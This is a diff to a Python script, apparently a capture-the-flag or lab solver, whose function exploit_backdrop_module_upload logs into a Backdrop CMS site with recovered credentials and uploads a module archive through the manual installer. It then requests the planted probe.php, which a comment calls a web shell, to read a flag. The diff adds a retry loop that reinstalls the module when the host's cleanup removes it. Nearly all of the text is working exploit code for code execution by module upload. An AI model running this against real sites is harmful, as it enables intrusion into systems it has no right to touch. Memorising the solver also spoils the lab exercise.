@@ -85,46 +85,52 @@ def exploit_backdrop_module_upload(username: str, password: str) -> None:
     authenticated.raise_for_status()
     assert "Dog Blog" in get(session, "admin/content").text, "Recovered CMS credentials did not authenticate"
 
-    installer = get(session, "admin/installer/manual")
-    soup = BeautifulSoup(installer.text, "html.parser")
-    form = next(
-        (item for item in soup.select("form") if item.select_one('input[type="file"][name]')),
-        None,
-    )
-    assert form is not None, "Native Backdrop manual project installer is unavailable"
-    file_input = form.select_one('input[type="file"][name]')
-    fields = form_fields(form)
-    fields["op"] = "Install"
-    upload = session.post(
-        urljoin(installer.url, form.get("action", installer.url)),
-        data=fields,
-        files={file_input["name"]: ("ttpaudit.tar.gz", module_archive(), "application/gzip")},
-        timeout=45,
-    )
-    upload.raise_for_status()
-    assert not BeautifulSoup(upload.text, "html.parser").select(".messages.error, .messages--error"), (
-        "Native Backdrop installer rejected the uploaded module"
-    )
-
     probe = None
-    for _ in range(15):
-        candidate = session.get(urljoin(BASE, "modules/ttpaudit/probe.php"), timeout=20)
-        if candidate.status_code == 200 and EXPECTED_WEB in candidate.text:
-            probe = candidate
+    for install_attempt in range(3):
+        installer = get(session, "admin/installer/manual")
+        soup = BeautifulSoup(installer.text, "html.parser")
+        form = next(
+            (item for item in soup.select("form") if item.select_one('input[type="file"][name]')),
+            None,
+        )
+        assert form is not None, "Native Backdrop manual project installer is unavailable"
+        file_input = form.select_one('input[type="file"][name]')
+        fields = form_fields(form)
+        fields["op"] = "Install"
+        upload = session.post(
+            urljoin(installer.url, form.get("action", installer.url)),
+            data=fields,
+            files={file_input["name"]: ("ttpaudit.tar.gz", module_archive(), "application/gzip")},
+            timeout=45,
+        )
+        upload.raise_for_status()
+        assert not BeautifulSoup(upload.text, "html.parser").select(".messages.error, .messages--error"), (
+            "Native Backdrop installer rejected the uploaded module"
+        )
+
+        for _ in range(15):
+            candidate = session.get(urljoin(BASE, "modules/ttpaudit/probe.php"), timeout=20)
+            if candidate.status_code == 200 and EXPECTED_WEB in candidate.text:
+                probe = candidate
+                break
+            # Follow the actual Backdrop batch/authorization links to complete
+            # installation; do not write files into the target container.
+            links = [
+                item["href"] for item in BeautifulSoup(upload.text, "html.parser").select("a[href]")
+                if "batch" in item["href"] or "authorize.php" in item["href"]
+            ]
+            if links:
+                upload = get(session, links[0])
+                continue
+            if "batch" in upload.url:
+                upload = get(session, upload.url)
+                continue
             break
-        # Follow the actual Backdrop batch/authorization links to complete
-        # installation; do not write files into the target container.
-        links = [
-            item["href"] for item in BeautifulSoup(upload.text, "html.parser").select("a[href]")
-            if "batch" in item["href"] or "authorize.php" in item["href"]
-        ]
-        if links:
-            upload = get(session, links[0])
-            continue
-        if "batch" in upload.url:
-            upload = get(session, upload.url)
-            continue
-        break
+        if probe is not None:
+            break
+        # The original host periodically removes uploaded modules. Reinstall
+        # if the cleanup task wins the race before the web shell is invoked.
+        print(f"Backdrop module disappeared before execution; reinstall attempt {install_attempt + 2}")
     assert probe is not None, "Uploaded module did not execute through the real Backdrop module path"
     assert probe.text.strip() == EXPECTED_WEB, "Web Flag did not match the immutable release"
     print("PASS: public HTTP Git disclosure -> native Backdrop login -> native module installer -> Web Flag")
